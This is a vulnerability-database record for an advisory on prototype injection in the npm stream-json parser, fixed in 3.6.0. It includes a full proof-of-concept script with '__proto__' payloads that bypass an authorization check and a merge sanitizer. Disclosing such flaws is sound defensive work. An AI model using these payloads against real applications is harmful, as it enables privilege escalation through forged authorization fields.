@@ -1,0 +1,228 @@
+advisory_id: GHSA-mjw6-4jj6-33hc
+datasource_id: github_osv/GHSA-mjw6-4jj6-33hc
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-mjw6-4jj6-33hc/GHSA-mjw6-4jj6-33hc.json
+aliases:
+  - CVE-2026-104183
+summary: |
+  stream-json has a prototype pollution issue: Assembler writes this.current[this.key] on plain objects
+  ### Summary
+  A prototype-pollution vulnerability in stream-json lets attacker-controlled JSON replace a parsed object's prototype.
+
+  ### Details
+  The streaming JSON parser (StreamValues/StreamObject/jsonc variants) writes keys via plain assignment, so a __proto__ key replaces the parsed object's prototype with attacker-controlled content (verified 3.5.0 npm latest; native JSON.parse twin control stays clean). Parsing untrusted JSON is the contract. Assembler in Assembler.js.
+
+  ### PoC
+
+  Run:
+  ```bash
+  node poc-stream-json-proto-injection.mjs
+  ```
+
+  Full proof-of-concept source (poc-stream-json-proto-injection.mjs):
+  ```js
+  // stream-json v3.5.0 (npm latest) — local [[Prototype]] replacement via `__proto__` keys
+  // Class: prototype injection in a JSON deserializer (jsonparse/bser/jsonc-parser/plist family)
+  // Root cause: Assembler builds every object as a plain `Object` and writes
+  //   `this.current[this.key] = value` (src/core/assembler.js:160,180 — plain assignment,
+  //   ToPropertyKey → inherited Object.prototype __proto__ setter fires)
+  // Spec baseline: JSON.parse (CreateDataProperty) → own data property, no prototype change
+  // Run:  node poc-stream-json-proto-injection.mjs   (from C:/Users/rncb0/AppData/Local/Temp/0day/sj-lab)
+  import { parser } from 'stream-json';
+  import jsoncParser from 'stream-json/jsonc/Parser.js';
+  import { streamValues } from 'stream-json/streamers/stream-values.js';
+  import { streamObject } from 'stream-json/streamers/stream-object.js';
+  import { Readable } from 'node:stream';
+
+  const sv = (input, P = parser) => new Promise((res, rej) => {
+    const vals = [];
+    Readable.from([input]).pipe(P.asStream()).pipe(streamValues.asStream())
+      .on('data', d => vals.push(d.value)).on('end', () => res(vals)).on('error', rej);
+  });
+  const so = (input) => new Promise((res, rej) => {
+    const out = {};
+    Readable.from([input]).pipe(parser.asStream()).pipe(streamObject.asStream())
+      .on('data', d => { out[d.key] = d.value; }).on('end', () => res(out)).on('error', rej);
+  });
+
+  let pass = 0, fail = 0;
+  const check = (name, cond) => { if (cond) { pass++; console.log(`  PASS  ${name}`); } else { fail++; console.log(`  FAIL  ${name}`); } };
+
+  const INPUT = '{"__proto__":{"isAdmin":true,"role":"superuser"},"name":"bob","age":30}';
+  const baseline = JSON.parse(INPUT);
+  const sv1 = (await sv(INPUT))[0];
+  const so1 = await so(INPUT);
+  const jc1 = (await sv(INPUT, jsoncParser))[0];
+  const nested = (await sv('{"user":{"__proto__":{"isAdmin":true},"name":"alice"}}'))[0].user;
+  const arrProto = (await sv('{"__proto__":["isAdmin","role"],"name":"bob"}'))[0];
+  const prim = (await sv('{"__proto__":"x","name":"bob"}'))[0];
+  const ctor = (await sv('{"constructor":{"prototype":{"polluted":1}},"name":"bob"}'))[0];
+
+  console.log('== A. CORE VECTOR: __proto__ key → parsed object [[Prototype]] replaced (read-through injection) ==');
+  check('StreamValues: Object.keys hides __proto__/isAdmin (["name","age"])', JSON.stringify(Object.keys(sv1)) === '["name","age"]');
+  check('StreamValues: JSON.stringify hides injected props ({"name":"bob","age":30})', JSON.stringify(sv1) === '{"name":"bob","age":30}');
+  check('StreamValues: hasOwnProperty(isAdmin) === false (own-key allowlists pass)', !Object.prototype.hasOwnProperty.call(sv1, 'isAdmin'));
+  check('StreamValues: obj.isAdmin === true (INHERITED read-through)', sv1.isAdmin === true);
+  check('StreamValues: obj.role === "superuser"', sv1.role === 'superuser');
+  check('StreamValues: [[Prototype]] is NON-plain', Object.getPrototypeOf(sv1) !== Object.prototype);
+  check('StreamObject: same read-through (obj.isAdmin === true)', so1.isAdmin === true && Object.keys(so1).length === 2);
+  check('jsonc parser (comments variant): same read-through', jc1.isAdmin === true && JSON.stringify(Object.keys(jc1)) === '["name","age"]');
+  check('NESTED: user.isAdmin === true, own keys ["name"]', nested.isAdmin === true && JSON.stringify(Object.keys(nested)) === '["name"]');
+
+  console.log('== B. SPEC BASELINE (control): JSON.parse makes __proto__ an OWN data key ==');
+  check('JSON.parse: own __proto__ key visible', Object.keys(baseline).includes('__proto__'));
+  check('JSON.parse: isAdmin undefined (no read-through)', baseline.isAdmin === undefined);
+  check('JSON.parse: [[Prototype]] stays plain', Object.getPrototypeOf(baseline) === Object.prototype);
+
+  console.log('== C. VARIANT: array-valued __proto__ → parsed object becomes array-like ==');
+  check('proto is attacker Array (av[0]=="isAdmin", av[1]=="role")', arrProto[0] === 'isAdmin' && arrProto[1] === 'role');
+  check('legit data lands at attacker-indexed position (av[2]=="bob", length 3)', arrProto[2] === 'bob' && arrProto.length === 3);
+
+  console.log('== D. FAIL-CLOSED CONTROLS ==');
+  check('primitive __proto__ value: no-op, plain proto (spec semantics)', Object.getPrototypeOf(prim) === Object.prototype && Object.keys(prim).length === 1);
+  check('constructor key: harmless own prop', Object.prototype.hasOwnProperty.call(ctor, 'constructor') && ({}).polluted === undefined);
+  check('NO GLOBAL Object.prototype pollution', ({}).polluted === undefined && ({}).isAdmin === undefined);
+
+  console.log('== E. IMPACT: auth/flag decisions read attacker values; hardened-merge bypass ==');
+  const authorize = o => o.isAdmin === true && o.role === 'superuser';
+  check('authorize(stream-json obj) === true (GRANT)', authorize(sv1) === true);
+  check('authorize(JSON.parse twin) === false (DENY — control)', authorize(baseline) === false);
+  const target = { theme: 'light' };
+  for (const k in sv1) target[k] = sv1[k];        // typical naive/hardened merge (for-in)
+  check('merge copies INHERITED isAdmin as OWN prop onto target (skip-__proto__ sanitizer defeated)',
+        Object.prototype.hasOwnProperty.call(target, 'isAdmin') && target.isAdmin === true);
+  const t2 = { theme: 'light' };
+  for (const k in baseline) t2[k] = baseline[k];   // JSON.parse twin stays clean
+  check('merge of JSON.parse twin has NO isAdmin (control)', !Object.prototype.hasOwnProperty.call(t2, 'isAdmin'));
+
+  console.log(`\nRESULT: ${pass} PASS / ${fail} FAIL`);
+  process.exit(fail ? 1 : 0);
+
+  ```
+
+  Observed output (verbatim, Node 24.15.0, Windows):
+  ```
+  RESULT: 21 PASS / 0 FAIL
+  ```
+
+  ### Impact
+  Prototype pollution (CWE-1321). Applications parsing attacker-influenced streaming JSON can have authorization checks read attacker-controlled values. Affects stream-json <= 3.5.0; no patched version exists.
+
+  ---
+
+  # Maintainer note on scope
+
+  The attack vector is local — stream-json's documented input is data the user owns (database dumps, exports, logs); it is not designed for JSON from the open internet, and the docs now say so. The parsed object's prototype was replaced (never the global `Object.prototype`); `"__proto__": null` additionally strips `Object.prototype` from the parsed object, so ordinary consumer code calling `hasOwnProperty()` throws. `Assembler` and `FlexAssembler` now create an own data property for a `__proto__` key, exactly as `JSON.parse` does.
+
+  ---
+impacted_packages:
+  - purl: pkg:npm/stream-json
+    affected_versions: vers:npm/<3.6.0
+    fixed_versions: vers:npm/3.6.0
+    affected_packages:
+      - pkg:npm/stream-json@0.0.1
+      - pkg:npm/stream-json@0.0.3
+      - pkg:npm/stream-json@0.0.4
+      - pkg:npm/stream-json@0.0.5
+      - pkg:npm/stream-json@0.1.0
+      - pkg:npm/stream-json@0.2.0
+      - pkg:npm/stream-json@0.2.1
+      - pkg:npm/stream-json@0.2.2
+      - pkg:npm/stream-json@0.3.0
+      - pkg:npm/stream-json@0.4.0
+      - pkg:npm/stream-json@0.4.1
+      - pkg:npm/stream-json@0.4.2
+      - pkg:npm/stream-json@0.5.0
+      - pkg:npm/stream-json@0.5.1
+      - pkg:npm/stream-json@0.5.2
+      - pkg:npm/stream-json@0.5.3
+      - pkg:npm/stream-json@0.6.0
+      - pkg:npm/stream-json@0.6.1
+      - pkg:npm/stream-json@1.0.0
+      - pkg:npm/stream-json@1.0.1
+      - pkg:npm/stream-json@1.0.2
+      - pkg:npm/stream-json@1.0.3
+      - pkg:npm/stream-json@1.1.0
+      - pkg:npm/stream-json@1.1.1
+      - pkg:npm/stream-json@1.1.2
+      - pkg:npm/stream-json@1.1.3
+      - pkg:npm/stream-json@1.1.4
+      - pkg:npm/stream-json@1.2.0
+      - pkg:npm/stream-json@1.2.1
+      - pkg:npm/stream-json@1.3.0
+      - pkg:npm/stream-json@1.3.1
+      - pkg:npm/stream-json@1.3.2
+      - pkg:npm/stream-json@1.3.3
+      - pkg:npm/stream-json@1.4.0
+      - pkg:npm/stream-json@1.4.1
+      - pkg:npm/stream-json@1.5.0
+      - pkg:npm/stream-json@1.6.0
+      - pkg:npm/stream-json@1.6.1
+      - pkg:npm/stream-json@1.7.0
+      - pkg:npm/stream-json@1.7.1
+      - pkg:npm/stream-json@1.7.2
+      - pkg:npm/stream-json@1.7.3
+      - pkg:npm/stream-json@1.7.4
+      - pkg:npm/stream-json@1.7.5
+      - pkg:npm/stream-json@1.8.0
+      - pkg:npm/stream-json@1.9.0
+      - pkg:npm/stream-json@1.9.1
+      - pkg:npm/stream-json@2.0.0
+      - pkg:npm/stream-json@2.1.0
+      - pkg:npm/stream-json@3.0.0
+      - pkg:npm/stream-json@3.1.0
+      - pkg:npm/stream-json@3.2.0
+      - pkg:npm/stream-json@3.3.0
+      - pkg:npm/stream-json@3.4.0
+      - pkg:npm/stream-json@3.5.0
+    fixed_packages:
+      - pkg:npm/stream-json@3.6.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/uhop/stream-json
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/uhop/stream-json
+        commit: 2f2d35bbb547306991ded6487a279154d865a358
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.1'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:N/I:L/A:L
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-mjw6-4jj6-33hc/GHSA-mjw6-4jj6-33hc.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-1321
+references:
+  - url: https://github.com/uhop/stream-json
+    reference_type:
+    reference_id:
+  - url: https://github.com/uhop/stream-json/commit/2f2d35bbb547306991ded6487a279154d865a358
+    reference_type:
+    reference_id:
+  - url: https://github.com/uhop/stream-json/releases/tag/3.6.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/uhop/stream-json/security/advisories/GHSA-mjw6-4jj6-33hc
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-104183
+    reference_type:
+    reference_id: CVE-2026-104183
+exploits: []
+status: Published
+date_published: '2026-10-05 22:49:19+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.6'
+  risk_score: '2.3'
